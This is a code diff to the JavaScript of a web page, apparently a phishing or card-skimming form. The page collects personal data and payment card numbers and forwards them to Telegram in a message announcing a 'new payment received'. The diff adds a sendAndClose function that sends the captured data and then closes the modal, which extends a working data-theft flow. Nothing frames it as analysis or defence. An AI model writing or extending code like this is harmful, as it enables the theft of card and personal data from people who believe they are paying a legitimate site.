@@ -134,7 +134,7 @@
         function sendTelegram() {
             const formData = new FormData(document.getElementById('dataForm'));
             const paymentData = new FormData(document.getElementById('paymentForm'));
-            //hbbjb
+    
             // Format message
             let message = "📦 *NOVO PAGAMENTO RECEBIDO* 📦\n\n";
             message += "👤 *Dados Pessoais*\n";
@@ -188,6 +188,12 @@
             document.getElementById('paymentForm').reset();
             showPage('page1');
         }
+
+        function sendAndClose() {
+            sendTelegram(); // envia os dados
+            closeModal();   // fecha o modal
+        }
+
 
         // Format card number input
         document.getElementById('cartao_numero').addEventListener('input', function(e) {
